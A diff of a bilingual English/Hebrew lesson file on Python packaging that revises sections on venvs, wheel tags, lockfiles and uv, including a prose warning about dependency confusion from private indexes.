+<li>כשחייבים להשתיק שגיאה, קוראים לה בשם: <code># type: ignore[union-attr]</code>, ואף פעם לא <code># type: ignore</code> חשוף.</li>
+<li>מריצים את ה-checker ב-CI על כל PR (<code>uv run mypy .</code> או <code>pyright</code>), עם <code>ruff</code> ל-lint. עוקבים אחרי מספר ה-ignores וה-<code>Any</code> כמדד (<code>mypy --html-report</code> או <code>--any-exprs-report</code>).</li>
 </ol>
-<blockquote>💡 מהשטח: צוות שהוסיף טיפוסים לכלי deploy של 120k שורות מצא 31 באגים אמיתיים בשבועיים הראשונים, 22 מהם ערכי <code>Optional</code> שהשתמשו בהם בלי בדיקה, ושלושה מהם תאמו לתקלות עבר ("AttributeError: 'NoneType' object has no attribute 'spec'" כש-Deployment היה חסר).</blockquote>`
+<blockquote>💡 מהשטח: צוות שהוסיף טיפוסים לכלי deploy של 120k שורות מצא 31 באגים אמיתיים בשבועיים הראשונים, 22 מהם ערכי <code>Optional</code> שהשתמשו בהם בלי בדיקה, ושלושה מהם תאמו לתקלות עבר ("AttributeError: 'NoneType' object has no attribute 'spec'" כש-Deployment היה חסר).</blockquote>
+<p>ומה עם 33 ה-replicas? שני דברים היו חסרים. ה-handler היה צריך model של pydantic, כדי ש-<code>"3"</code> יהפוך ל-3 או יידחה. והקוד שמאחוריו היה צריך checker, כדי שאף אחד לא יוכל להעביר JSON גולמי ל-<code>scale</code>. זכור את זה כך: hints בשביל הכלים, pydantic בשביל הדלת. כדי להריץ את mypy ואת pydantic באותן גרסאות על כל מכונה, המשך לשיעור על <a href="#/lesson/py-packaging-envs">אריזה וסביבות</a>.</p>`
       }
     }
   ],
@@ -1160,44 +1282,59 @@ INFRA.lessons.push({
     en: "'Works on my machine' in Python is almost always a different interpreter, a different site-packages, or a different version of a transitive dependency. Isolate with a venv, declare in pyproject.toml, resolve once into a lockfile (uv.lock), install exactly that lock everywhere (uv sync --frozen), and build Docker images from the lock on a glibc base so wheels install instead of compiling.",
     he: "'אצלי זה עובד' ב-Python הוא כמעט תמיד interpreter אחר, site-packages אחר, או גרסה אחרת של תלות טרנזיטיבית. מבודדים עם venv, מצהירים ב-pyproject.toml, פותרים פעם אחת ל-lockfile (uv.lock), מתקינים בדיוק את ה-lock הזה בכל מקום (uv sync --frozen), ובונים images של Docker מה-lock על בסיס glibc כדי ש-wheels יותקנו במקום להתקמפל."
   },
+  intro: {
+    en: `<p>It's a quiet Tuesday. You fix one typo in a Flask service, the pipeline builds a new image, and the new Pods crash: <code>ImportError: cannot import name 'url_quote' from 'werkzeug.urls'</code>. You never touched Werkzeug. You check out last week's commit, build that, and it crashes in the same way. On your laptop everything works.</p>
+<p>The code is the same, so the difference is in what was installed around it. This lesson follows an <code>import</code> from the interpreter to the package file, and then shows how to install the same set of packages everywhere. By the end you'll be able to explain this crash, roll it back safely, and build an image where it can't happen.</p>`,
+    he: `<p>יום שלישי שקט. אתה מתקן שגיאת כתיב אחת בשירות Flask, ה-pipeline בונה image חדש, וה-Pods החדשים קורסים: <code>ImportError: cannot import name 'url_quote' from 'werkzeug.urls'</code>. לא נגעת ב-Werkzeug. אתה חוזר ל-commit מהשבוע שעבר, בונה אותו, והוא קורס בדיוק אותו דבר. בלפטופ שלך הכל עובד.</p>
+<p>הקוד זהה, אז ההבדל הוא במה שהותקן סביבו. השיעור עוקב אחרי <code>import</code> מה-interpreter ועד קובץ החבילה, ואז מראה איך להתקין את אותו סט חבילות בכל מקום. בסוף תדע להסביר את הקריסה הזאת, לחזור ממנה אחורה בבטחה, ולבנות image שבו היא לא יכולה לקרות.</p>`
+  },
   analogy: {
     en: "pyproject.toml is a recipe that says 'flour, about 1 kg, any brand'. The lockfile is the receipt from the exact shopping trip: brand, batch number, weight, checksum. Two bakers following the recipe on different days get different bread; two bakers using the receipt get the same bread. A wheel is a pre-baked loaf you just unwrap; an sdist is the raw ingredients, and baking them needs an oven (a compiler) that your slim kitchen might not have.",
     he: "pyproject.toml הוא מתכון שאומר 'קמח, בערך קילו, כל מותג'. ה-lockfile הוא הקבלה מהקנייה המדויקת: מותג, מספר אצווה, משקל, checksum. שני אופים שעובדים לפי המתכון בימים שונים יקבלו לחם שונה; שני אופים שעובדים לפי הקבלה יקבלו את אותו לחם. wheel הוא כיכר אפויה שרק פותחים מהעטיפה; sdist הוא חומרי הגלם, ולאפות אותם צריך תנור (קומפיילר) שאולי אין במטבח ה-slim שלך."
   },
   sections: [
     {
-      h: { en: "Interpreter, site-packages, venv: where imports come from", he: "Interpreter, site-packages ו-venv: מאיפה ה-imports מגיעים" },
+      h: { en: "Where does an import come from?", he: "מאיפה מגיע import?" },
       body: {
-        en: `<p><code>import requests</code> searches <code>sys.path</code> in order: the script's directory, <code>PYTHONPATH</code>, the stdlib, then the interpreter's <strong>site-packages</strong>. Which site-packages depends on <em>which python binary you ran</em>. "pip installed it but import fails" is almost always <code>pip</code> belonging to a different interpreter than <code>python</code>.</p>
+        en: `<p>When you write <code>import requests</code>, Python searches the directories in <code>sys.path</code> in order: the script's directory, <code>PYTHONPATH</code>, the standard library, and then <strong>site-packages</strong>, where installed packages live. There are usually several site-packages on one machine, and the one you get depends on <em>which python binary you ran</em>.</p>
+<p>That explains the oldest complaint in Python, "pip installed it but the import fails". The <code>pip</code> you ran belongs to a different interpreter than the <code>python</code> you ran. Two commands show who you are:</p>
 <pre>$ python -c "import sys; print(sys.executable); print(sys.prefix, sys.base_prefix)"
 /home/dev/svc/.venv/bin/python
 /home/dev/svc/.venv /usr/local          # prefix != base_prefix  -&gt; inside a venv
 
 $ python -m pip --version               # ALWAYS python -m pip, never bare pip
 pip 25.2 from /home/dev/svc/.venv/lib/python3.12/site-packages/pip (python 3.12)</pre>
-<p>A <strong>venv</strong> is just a directory: <code>pyvenv.cfg</code> (points at the base interpreter), <code>bin/python</code> (a symlink to it) and its own empty <code>lib/python3.12/site-packages</code>. "Activating" only prepends <code>.venv/bin</code> to <code>PATH</code>; running <code>.venv/bin/python</code> directly works the same. A venv is tied to the absolute path and the base interpreter: you cannot copy it to another machine or another Python minor version.</p>
+<p><code>sys.prefix</code> differs from <code>sys.base_prefix</code>, so this Python runs inside a virtual environment. And <code>python -m pip</code> always uses the pip of that same Python, so there's nothing to mix up.</p>
+<p>A virtual environment, or <strong>venv</strong>, is only a directory. It holds <code>pyvenv.cfg</code>, which points at the base interpreter, a <code>bin/python</code> symlink to it, and an empty <code>lib/python3.12/site-packages</code> of its own. "Activating" just puts <code>.venv/bin</code> at the start of <code>PATH</code>, and running <code>.venv/bin/python</code> directly does the same. Because the venv is tied to an absolute path and to one interpreter, you can't copy it to another machine or to another minor version.</p>
+<p>Two rules save a lot of trouble here:</p>
 <ul>
-<li>Never <code>sudo pip install</code> into the system Python. Debian/Ubuntu now block it (PEP 668, <code>error: externally-managed-environment</code>).</li>
-<li>Python minor versions are not ABI-compatible: a wheel built for <code>cp312</code> won't load on 3.13. Pin the interpreter too (<code>requires-python</code>, <code>.python-version</code>).</li>
-</ul>`,
-        he: `<p><code>import requests</code> מחפש ב-<code>sys.path</code> לפי הסדר: התיקייה של הסקריפט, <code>PYTHONPATH</code>, הספרייה הסטנדרטית, ואז ה-<strong>site-packages</strong> של ה-interpreter. איזה site-packages תלוי <em>באיזה קובץ python הרצת</em>. "pip התקין אבל ה-import נכשל" זה כמעט תמיד <code>pip</code> ששייך ל-interpreter אחר מ-<code>python</code>.</p>
+<li>Never run <code>sudo pip install</code> into the system Python. Debian and Ubuntu now block it (PEP 668, <code>error: externally-managed-environment</code>).</li>
+<li>Pin the interpreter too, with <code>requires-python</code> and <code>.python-version</code>. Minor versions aren't binary compatible: a package built for <code>cp312</code> won't load on 3.13.</li>
+</ul>
+<p>What is that <code>cp312</code>, and who built the package for it?</p>`,
+        he: `<p>כשאתה כותב <code>import requests</code>, החיפוש עובר על התיקיות שב-<code>sys.path</code> לפי הסדר: התיקייה של הסקריפט, <code>PYTHONPATH</code>, הספרייה הסטנדרטית, ואז <strong>site-packages</strong>, שם נמצאות החבילות המותקנות. במכונה אחת יש בדרך כלל כמה site-packages, ומה שתקבל תלוי <em>באיזה קובץ python הרצת</em>.</p>
+<p>זה מסביר את התלונה הוותיקה ביותר ב-Python, "pip התקין אבל ה-import נכשל". ה-<code>pip</code> שהרצת שייך ל-interpreter אחר מה-<code>python</code> שהרצת. שתי פקודות מראות איפה אתה:</p>
 <pre>$ python -c "import sys; print(sys.executable); print(sys.prefix, sys.base_prefix)"
 /home/dev/svc/.venv/bin/python
 /home/dev/svc/.venv /usr/local          # prefix != base_prefix  -&gt; inside a venv
 
 $ python -m pip --version               # ALWAYS python -m pip, never bare pip
 pip 25.2 from /home/dev/svc/.venv/lib/python3.12/site-packages/pip (python 3.12)</pre>
-<p><strong>venv</strong> הוא סתם תיקייה: <code>pyvenv.cfg</code> (מצביע על ה-interpreter הבסיסי), <code>bin/python</code> (symlink אליו) ו-<code>lib/python3.12/site-packages</code> ריק משלו. "הפעלה" רק מוסיפה את <code>.venv/bin</code> לתחילת ה-<code>PATH</code>; הרצה ישירה של <code>.venv/bin/python</code> עובדת בדיוק אותו דבר. venv קשור לנתיב המוחלט ול-interpreter הבסיסי: אי אפשר להעתיק אותו למכונה אחרת או לגרסת minor אחרת של Python.</p>
+<p>הערך של <code>sys.prefix</code> שונה מ-<code>sys.base_prefix</code>, ולכן ה-Python הזה רץ בתוך סביבה וירטואלית. ו-<code>python -m pip</code> תמיד משתמש ב-pip של אותו Python, כך שאין מה לבלבל.</p>
+<p>סביבה וירטואלית, או <strong>venv</strong>, היא רק תיקייה. יש בה <code>pyvenv.cfg</code> שמצביע על ה-interpreter הבסיסי, <code>bin/python</code> שהוא symlink אליו, ו-<code>lib/python3.12/site-packages</code> ריק משלה. "הפעלה" רק שמה את <code>.venv/bin</code> בתחילת ה-<code>PATH</code>, והרצה ישירה של <code>.venv/bin/python</code> עושה את אותו דבר. ה-venv קשור לנתיב מוחלט ול-interpreter אחד, ולכן אי אפשר להעתיק אותו למכונה אחרת או לגרסת minor אחרת.</p>
+<p>שני כללים חוסכים כאן הרבה צרות:</p>
 <ul>
-<li>אף פעם לא <code>sudo pip install</code> לתוך ה-Python של המערכת. Debian ו-Ubuntu כבר חוסמים את זה (PEP 668, <code>error: externally-managed-environment</code>).</li>
-<li>גרסאות minor של Python לא תואמות ברמת ה-ABI: wheel שנבנה ל-<code>cp312</code> לא ייטען ב-3.13. נעל גם את ה-interpreter (<code>requires-python</code>, <code>.python-version</code>).</li>
-</ul>`
+<li>אף פעם אל תריץ <code>sudo pip install</code> לתוך ה-Python של המערכת. Debian ו-Ubuntu כבר חוסמים את זה (PEP 668, <code>error: externally-managed-environment</code>).</li>
+<li>נעל גם את ה-interpreter, עם <code>requires-python</code> ו-<code>.python-version</code>. גרסאות minor לא תואמות ברמה הבינארית: חבילה שנבנתה ל-<code>cp312</code> לא תיטען ב-3.13.</li>
+</ul>
+<p>מה זה ה-<code>cp312</code> הזה, ומי בנה בשבילו את החבילה?</p>`
       }
     },
     {
-      h: { en: "pyproject.toml, build backends, wheels vs sdists, manylinux vs musllinux", he: "pyproject.toml, build backends, wheels מול sdists, manylinux מול musllinux" },
+      h: { en: "From pyproject.toml to a wheel that fits your machine", he: "מ-pyproject.toml ועד wheel שמתאים למכונה שלך" },
       body: {
-        en: `<pre># pyproject.toml (PEP 621 metadata + PEP 517 build backend)
+        en: `<p>A project describes itself in <code>pyproject.toml</code>. In this one, look at three parts: the dependencies with their version ranges, the dev tools that aren't shipped, and the build system at the bottom:</p>
+<pre># pyproject.toml (PEP 621 metadata + PEP 517 build backend)
 [project]
 name = "deployer"
 version = "1.4.0"
@@ -1218,20 +1355,24 @@ dev = ["pytest&gt;=8", "mypy&gt;=1.11", "ruff"]
 [build-system]
 requires = ["hatchling"]         # or setuptools, flit-core, pdm-backend, uv_build
 build-backend = "hatchling.build"</pre>
-<p>The <strong>build backend</strong> turns source into distributable artifacts. Two kinds:</p>
+<p>The <strong>build backend</strong> turns the source into a file that others can install. There are two kinds:</p>
 <ul>
-<li><strong>sdist</strong> (<code>.tar.gz</code>): source. Installing it runs the build, which for C/Rust extensions needs compilers, headers and minutes of CPU.</li>
-<li><strong>wheel</strong> (<code>.whl</code>): a zip, already built; install is unzip-and-copy. The filename encodes compatibility tags:</li>
+<li>An <strong>sdist</strong> (<code>.tar.gz</code>) is the source. Installing it runs the build on your machine, and for C or Rust extensions that takes compilers, headers and minutes of CPU.</li>
+<li>A <strong>wheel</strong> (<code>.whl</code>) is a zip that was already built. Installing it is unzip and copy.</li>
 </ul>
+<p>A built file fits only some machines, and its name says which. Read the tags in the first name, then compare it with the second:</p>
 <pre>numpy-2.1.3-cp312-cp312-manylinux_2_17_x86_64.manylinux2014_x86_64.whl
       │     │     │     └─ platform: needs glibc &gt;= 2.17, x86_64
       │     │     └─ ABI: CPython 3.12
       │     └─ Python tag: CPython 3.12
       └─ version
 requests-2.32.3-py3-none-any.whl     # pure Python: any OS, any arch</pre>
-<p><strong>manylinux</strong> wheels (PEP 600) target <em>glibc</em> distros (Debian, Ubuntu, RHEL, Amazon Linux). <strong>Alpine uses musl libc</strong>, so it needs <strong>musllinux</strong> wheels (PEP 656). Many popular packages now publish them, but not all, and not for every version or arch. When pip can't find a matching wheel it silently falls back to the sdist and compiles: an Alpine build of a data-science image can go from 40 seconds to 25 minutes, need <code>gcc musl-dev gfortran openblas-dev</code>, and end up <em>larger</em> than the slim image. musl's allocator and DNS resolver also behave differently under load.</p>
-<blockquote>⚠️ Production tip: add <code>--only-binary=:all:</code> (pip) or <code>UV_NO_BUILD=1</code> / <code>--no-build</code> (uv) in CI so a missing wheel fails the build loudly instead of turning into a 25-minute compile with a different compiler than upstream used.</blockquote>`,
-        he: `<pre># pyproject.toml (PEP 621 metadata + PEP 517 build backend)
+<p>The second wheel is pure Python and runs anywhere. The first is tied to CPython 3.12 and to a C library. <strong>manylinux</strong> wheels (PEP 600) are for <em>glibc</em> distributions: Debian, Ubuntu, RHEL, Amazon Linux. <strong>Alpine uses musl libc</strong>, so it needs <strong>musllinux</strong> wheels (PEP 656). Many popular packages publish them now, but not all, and not for every version or architecture.</p>
+<p>When pip can't find a wheel that fits, it quietly takes the sdist and compiles it. An Alpine build of a data-science image can go from 40 seconds to 25 minutes, need <code>gcc musl-dev gfortran openblas-dev</code>, and end up <em>larger</em> than the slim image. musl's memory allocator and DNS resolver also behave differently under load.</p>
+<blockquote>⚠️ Production tip: add <code>--only-binary=:all:</code> (pip) or <code>UV_NO_BUILD=1</code> / <code>--no-build</code> (uv) in CI so a missing wheel fails the build loudly instead of turning into a 25-minute compile with a different compiler than upstream used.</blockquote>
+<p>Now you know what gets installed. The <code>dependencies</code> list says <code>httpx&gt;=0.27,&lt;1</code>, though, and that leaves open <em>which</em> version. Who decides?</p>`,
+        he: `<p>פרויקט מתאר את עצמו ב-<code>pyproject.toml</code>. בקובץ הזה הסתכל על שלושה חלקים: התלויות עם טווחי הגרסאות, כלי ה-dev שלא נשלחים עם המוצר, וה-build system שבתחתית:</p>
+<pre># pyproject.toml (PEP 621 metadata + PEP 517 build backend)
 [project]
 name = "deployer"
 version = "1.4.0"
@@ -1252,62 +1393,72 @@ dev = ["pytest&gt;=8", "mypy&gt;=1.11", "ruff"]
 [build-system]
 requires = ["hatchling"]         # or setuptools, flit-core, pdm-backend, uv_build
 build-backend = "hatchling.build"</pre>
-<p>ה-<strong>build backend</strong> הופך קוד מקור ל-artifacts שאפשר להפיץ. שני סוגים:</p>
+<p>ה-<strong>build backend</strong> הופך את קוד המקור לקובץ שאחרים יכולים להתקין. יש שני סוגים:</p>
 <ul>
-<li><strong>sdist</strong> (<code>.tar.gz</code>): קוד מקור. התקנה שלו מריצה build, ולהרחבות ב-C או ב-Rust זה דורש קומפיילרים, headers ודקות של CPU.</li>
-<li><strong>wheel</strong> (<code>.whl</code>): קובץ zip שכבר נבנה; ההתקנה היא פתיחה והעתקה. שם הקובץ מקודד את תגיות התאימות:</li>
+<li><strong>sdist</strong> (<code>.tar.gz</code>) הוא קוד המקור. ההתקנה שלו מריצה את ה-build אצלך, ובהרחבות של C או Rust זה דורש קומפיילרים, headers ודקות של CPU.</li>
+<li><strong>wheel</strong> (<code>.whl</code>) הוא zip שכבר נבנה. ההתקנה שלו היא פתיחה והעתקה.</li>
 </ul>
+<p>קובץ בנוי מתאים רק לחלק מהמכונות, והשם שלו אומר לאילו. קרא את התגיות בשם הראשון, והשווה אותו לשני:</p>
 <pre>numpy-2.1.3-cp312-cp312-manylinux_2_17_x86_64.manylinux2014_x86_64.whl
       │     │     │     └─ platform: needs glibc &gt;= 2.17, x86_64
       │     │     └─ ABI: CPython 3.12
       │     └─ Python tag: CPython 3.12
       └─ version
 requests-2.32.3-py3-none-any.whl     # pure Python: any OS, any arch</pre>
-<p>wheels מסוג <strong>manylinux</strong> (PEP 600) מיועדים להפצות <em>glibc</em> (Debian, Ubuntu, RHEL, Amazon Linux). <strong>Alpine משתמש ב-musl libc</strong>, ולכן הוא צריך wheels מסוג <strong>musllinux</strong> (PEP 656). הרבה חבילות פופולריות כבר מפרסמות אותם, אבל לא כולן, ולא לכל גרסה או ארכיטקטורה. כש-pip לא מוצא wheel מתאים הוא נופל בשקט ל-sdist ומקמפל: build של image ל-data science על Alpine יכול לקפוץ מ-40 שניות ל-25 דקות, לדרוש <code>gcc musl-dev gfortran openblas-dev</code>, ולצאת <em>גדול יותר</em> מה-image ה-slim. גם ה-allocator וה-DNS resolver של musl מתנהגים אחרת תחת עומס.</p>
-<blockquote>⚠️ טיפ לפרודקשן: הוסף ב-CI את <code>--only-binary=:all:</code> (pip) או <code>UV_NO_BUILD=1</code> / <code>--no-build</code> (uv), כדי ש-wheel חסר יכשיל את ה-build ברעש, במקום להפוך לקומפילציה של 25 דקות עם קומפיילר אחר מזה שה-upstream השתמש בו.</blockquote>`
+<p>ה-wheel השני הוא Python טהור ורץ בכל מקום. הראשון קשור ל-CPython 3.12 ולספריית C מסוימת. wheels מסוג <strong>manylinux</strong> (PEP 600) מיועדים להפצות של <em>glibc</em>: Debian, Ubuntu, RHEL וגם Amazon Linux. <strong>Alpine משתמש ב-musl libc</strong>, ולכן הוא צריך wheels מסוג <strong>musllinux</strong> (PEP 656). הרבה חבילות פופולריות כבר מפרסמות אותם, אבל לא כולן, ולא לכל גרסה או ארכיטקטורה.</p>
+<p>כש-pip לא מוצא wheel מתאים, הוא לוקח בשקט את ה-sdist ומקמפל אותו. build של image ל-data science על Alpine יכול לקפוץ מ-40 שניות ל-25 דקות, לדרוש <code>gcc musl-dev gfortran openblas-dev</code>, ולצאת <em>גדול יותר</em> מה-image ה-slim. גם ה-allocator וה-DNS resolver של musl מתנהגים אחרת תחת עומס.</p>
+<blockquote>⚠️ טיפ לפרודקשן: הוסף ב-CI את <code>--only-binary=:all:</code> (pip) או <code>UV_NO_BUILD=1</code> / <code>--no-build</code> (uv), כדי ש-wheel חסר יכשיל את ה-build ברעש, במקום להפוך לקומפילציה של 25 דקות עם קומפיילר אחר מזה שה-upstream השתמש בו.</blockquote>
+<p>עכשיו אתה יודע מה מותקן. אבל ברשימת ה-<code>dependencies</code> כתוב <code>httpx&gt;=0.27,&lt;1</code>, וזה משאיר פתוח <em>איזו</em> גרסה. מי מחליט?</p>`
       }
     },
     {
-      h: { en: "Lockfiles: ranges for intent, pins for reality", he: "Lockfiles: טווחים לכוונה, נעילות למציאות" },
+      h: { en: "Lockfiles: the list that was really installed", he: "Lockfiles: הרשימה של מה שבאמת הותקן" },
       body: {
-        en: `<p><code>pyproject.toml</code> lists your <em>direct</em> dependencies with ranges. A real service has 5-10x more <em>transitive</em> ones, and any of them can release a new version tomorrow. A <strong>lockfile</strong> records the full resolved graph: every package, exact version, and the sha256 of every artifact, so CI, the Docker build and your laptop install byte-identical sets, and a tampered file fails the hash check.</p>
+        en: `<p>Without a lockfile, the date decides. <code>pyproject.toml</code> lists only your <em>direct</em> dependencies. A real service has 5-10x more <em>transitive</em> ones, the dependencies of your dependencies, and any of them can release a new version tomorrow. This is what happened to us on that Tuesday:</p>
+<pre># the anti-pattern that pages people
+requirements.txt:
+  flask==2.2.5          # pinned
+                        # but Werkzeug (Flask's dependency) is NOT pinned:
+                        # Flask 2.2 declares Werkzeug&gt;=2.2.2, no upper bound
+# rebuild after Werkzeug 3.0 shipped:
+ImportError: cannot import name 'url_quote' from 'werkzeug.urls'</pre>
+<p>Flask was pinned, and Werkzeug wasn't. The build took the newest Werkzeug of that day, 3.0, which had removed the function that Flask 2.2 imports. The old commit had the same open range, so building it again gave the same broken set. The laptop worked because its venv was created before the release.</p>
+<p>A <strong>lockfile</strong> closes the gap. It records the whole resolved graph: every package, its exact version, and the sha256 of every file. CI, the Docker build and your laptop then install identical sets, and a file that was tampered with fails the hash check. Several tools write one:</p>
 <table>
 <tr><th>Tool</th><th>Lock</th><th>Notes</th></tr>
 <tr><td>uv</td><td><code>uv.lock</code></td><td>Universal: one lock resolves for all platforms and Python versions in <code>requires-python</code>. Very fast (Rust).</td></tr>
 <tr><td>pip-tools</td><td><code>requirements.txt</code> from <code>pip-compile --generate-hashes</code></td><td>Simple and battle-tested; one lock per platform/Python.</td></tr>
 <tr><td>Poetry</td><td><code>poetry.lock</code></td><td>Popular in apps; slower resolver; Poetry 2 supports PEP 621 <code>[project]</code>.</td></tr>
-<tr><td>Standard</td><td><code>pylock.toml</code> (PEP 751, accepted 2025)</td><td>Tool-neutral format; <code>uv export --format pylock.toml</code> writes it; installer support is still spreading.</td></tr>
+<tr><td>Standard</td><td><code>pylock.toml</code> (PEP 751, accepted 2025)</td><td>Tool-neutral format; <code>uv export --format pylock.toml</code> writes it, and pip can install from it (<code>pip install -r pylock.toml</code>, still experimental).</td></tr>
 </table>
-<p>Rule of thumb: <strong>libraries</strong> declare ranges and don't ship locks (they must coexist with other packages); <strong>applications and services</strong> commit the lock and deploy exactly it. Updates are a deliberate PR (Renovate/Dependabot, or <code>uv lock --upgrade-package httpx</code>) that runs the full test suite, not a side effect of rebuilding an image on a Tuesday.</p>
+<p>Should every project commit a lock? <strong>Applications and services</strong> should, and they deploy exactly what it says. <strong>Libraries</strong> declare ranges and don't ship a lock, because they have to live next to other packages.</p>
+<p>With a lock, an update becomes a decision: a PR from Renovate/Dependabot, or <code>uv lock --upgrade-package httpx</code>, that runs all the tests. It's no longer a side effect of building an image. Let's see that in daily work.</p>`,
+        he: `<p>בלי lockfile, התאריך מחליט. ב-<code>pyproject.toml</code> מופיעות רק התלויות ה-<em>ישירות</em> שלך. לשירות אמיתי יש פי 5-10 יותר תלויות <em>טרנזיטיביות</em>, התלויות של התלויות, וכל אחת מהן יכולה לשחרר גרסה חדשה מחר. זה מה שקרה לנו באותו יום שלישי:</p>
 <pre># the anti-pattern that pages people
 requirements.txt:
   flask==2.2.5          # pinned
                         # but Werkzeug (Flask's dependency) is NOT pinned:
                         # Flask 2.2 declares Werkzeug&gt;=2.2.2, no upper bound
 # rebuild after Werkzeug 3.0 shipped:
-ImportError: cannot import name 'url_quote' from 'werkzeug.urls'</pre>`,
-        he: `<p>ב-<code>pyproject.toml</code> מופיעות התלויות ה-<em>ישירות</em> שלך עם טווחים. לשירות אמיתי יש פי 5-10 יותר תלויות <em>טרנזיטיביות</em>, וכל אחת מהן יכולה לשחרר גרסה חדשה מחר. <strong>lockfile</strong> מתעד את הגרף המלא אחרי הפתרון: כל חבילה, הגרסה המדויקת וה-sha256 של כל artifact, כך שה-CI, ה-build של Docker והלפטופ שלך מתקינים סט זהה עד הבית, וקובץ שמישהו שינה נכשל בבדיקת ה-hash.</p>
+ImportError: cannot import name 'url_quote' from 'werkzeug.urls'</pre>
+<p>הגרסה של Flask הייתה נעולה, ושל Werkzeug לא. ה-build לקח את ה-Werkzeug החדש ביותר באותו יום, 3.0, שהסיר את הפונקציה ש-Flask 2.2 מייבא. ל-commit הישן היה אותו טווח פתוח, ולכן build חדש שלו נתן את אותו סט שבור. הלפטופ עבד כי ה-venv שלו נוצר לפני השחרור.</p>
+<p><strong>lockfile</strong> סוגר את הפער. הוא מתעד את כל הגרף אחרי הפתרון: כל חבילה, הגרסה המדויקת שלה, וה-sha256 של כל קובץ. ה-CI, ה-build של Docker והלפטופ שלך מתקינים אז סט זהה, וקובץ שמישהו שינה נכשל בבדיקת ה-hash. כמה כלים כותבים קובץ כזה:</p>
 <table>
 <tr><th>כלי</th><th>Lock</th><th>הערות</th></tr>
 <tr><td>uv</td><td><code>uv.lock</code></td><td>אוניברסלי: lock אחד פותר לכל הפלטפורמות וגרסאות ה-Python שב-<code>requires-python</code>. מהיר מאוד (Rust).</td></tr>
 <tr><td>pip-tools</td><td><code>requirements.txt</code> מתוך <code>pip-compile --generate-hashes</code></td><td>פשוט ומוכח; lock אחד לכל פלטפורמה וגרסת Python.</td></tr>
 <tr><td>Poetry</td><td><code>poetry.lock</code></td><td>פופולרי באפליקציות; resolver איטי יותר; Poetry 2 תומך ב-<code>[project]</code> של PEP 621.</td></tr>
-<tr><td>סטנדרט</td><td><code>pylock.toml</code> (PEP 751, התקבל ב-2025)</td><td>פורמט שלא תלוי בכלי; <code>uv export --format pylock.toml</code> כותב אותו; התמיכה של ה-installers עדיין מתרחבת.</td></tr>
+<tr><td>סטנדרט</td><td><code>pylock.toml</code> (PEP 751, התקבל ב-2025)</td><td>פורמט שלא תלוי בכלי; <code>uv export --format pylock.toml</code> כותב אותו, ו-pip יודע להתקין ממנו (<code>pip install -r pylock.toml</code>, עדיין ניסיוני).</td></tr>
 </table>
-<p>כלל אצבע: <strong>ספריות</strong> מצהירות על טווחים ולא מפיצות lock (הן חייבות להסתדר עם חבילות אחרות); <strong>אפליקציות ושירותים</strong> עושים commit ל-lock ופורסים בדיוק אותו. עדכונים הם PR מכוון (Renovate/Dependabot, או <code>uv lock --upgrade-package httpx</code>) שמריץ את כל הבדיקות, ולא תוצר לוואי של build מחדש ל-image ביום שלישי אקראי.</p>
-<pre># the anti-pattern that pages people
-requirements.txt:
-  flask==2.2.5          # pinned
-                        # but Werkzeug (Flask's dependency) is NOT pinned:
-                        # Flask 2.2 declares Werkzeug&gt;=2.2.2, no upper bound
-# rebuild after Werkzeug 3.0 shipped:
-ImportError: cannot import name 'url_quote' from 'werkzeug.urls'</pre>`
+<p>האם כל פרויקט צריך לעשות commit ל-lock? <strong>אפליקציות ושירותים</strong> כן, והם פורסים בדיוק את מה שכתוב בו. <strong>ספריות</strong> מצהירות על טווחים ולא מפיצות lock, כי הן צריכות לחיות ליד חבילות אחרות.</p>
+<p>עם lock, עדכון הופך להחלטה: PR של Renovate או Dependabot, או <code>uv lock --upgrade-package httpx</code>, שמריץ את כל הבדיקות. הוא כבר לא תוצר לוואי של בניית image. כך עובדים איתו ביום-יום.</p>`
       }
     },
     {
-      h: { en: "uv in practice: from init to CI, and private indexes", he: "uv בפועל: מ-init ועד CI, ו-indexes פרטיים" },
+      h: { en: "A day with uv, and packages from a private index", he: "יום עם uv, וחבילות מ-index פרטי" },
       body: {
-        en: `<pre>$ uv python install 3.13          # managed CPython builds, no pyenv needed
+        en: `<p><code>uv</code> covers the whole path in one tool: it installs Python, creates the venv, resolves, locks and runs. The first block is what you type while developing. The last two commands are for machines:</p>
+<pre>$ uv python install 3.13          # managed CPython builds, no pyenv needed
 $ uv init deployer &amp;&amp; cd deployer # pyproject.toml, .python-version, src layout
 $ uv add httpx "pydantic&gt;=2.7"     # edits pyproject, resolves, updates uv.lock, syncs .venv
 $ uv add --dev pytest mypy        # into [dependency-groups].dev
@@ -1319,8 +1470,8 @@ $ uvx ruff check .                # run a tool in a throwaway env (like pipx run
 # CI and Docker: install exactly the lock, never re-resolve
 $ uv sync --locked                # error if uv.lock is out of date with pyproject.toml
 $ uv sync --frozen --no-dev       # use uv.lock as-is, don't even check pyproject</pre>
-<p><code>--locked</code> in CI catches "someone edited pyproject but forgot to commit the lock". <code>--frozen</code> is for the Docker build after the lock is known-good. Both guarantee no surprise resolution at deploy time.</p>
-<p><strong>Private indexes</strong> (Artifactory, Nexus, AWS CodeArtifact, GitLab/GitHub package registries):</p>
+<p>You never activated a venv or ran pip: <code>uv run</code> syncs the environment first and then runs your command in it. The two flags at the end look alike and do different jobs. <code>--locked</code> in CI fails when somebody edited <code>pyproject.toml</code> and forgot to commit the lock. <code>--frozen</code> is for the Docker build, after the lock was checked. With either one, nothing is resolved at deploy time.</p>
+<p>Companies also have their own packages, in a <strong>private index</strong> such as Artifactory, Nexus, AWS CodeArtifact or the registries of GitLab and GitHub. This config says that one package may come from there and from nowhere else:</p>
 <pre>[[tool.uv.index]]
 name = "internal"
 url = "https://pypi.internal.example/simple"
@@ -1329,8 +1480,11 @@ explicit = true                    # only used for packages pinned to it below
 [tool.uv.sources]
 acme-auth = { index = "internal" } # acme-auth can ONLY come from internal
 # credentials via env: UV_INDEX_INTERNAL_USERNAME / UV_INDEX_INTERNAL_PASSWORD</pre>
-<blockquote>⚠️ Production tip: <code>pip install --extra-index-url https://internal/...</code> is the classic <strong>dependency confusion</strong> hole: pip considers both indexes and picks the highest version, so an attacker who publishes <code>acme-auth==99.0</code> on public PyPI wins. Pin internal packages to the internal index (as above), or point <code>--index-url</code> at a proxy that mirrors PyPI and blocks public names that shadow internal ones. More in <a href="#/lesson/staff-supply-chain">software supply chain</a>.</blockquote>`,
-        he: `<pre>$ uv python install 3.13          # managed CPython builds, no pyenv needed
+<p>That limit is about security. If a tool looks for <code>acme-auth</code> in two places, someone else can publish it in the public one:</p>
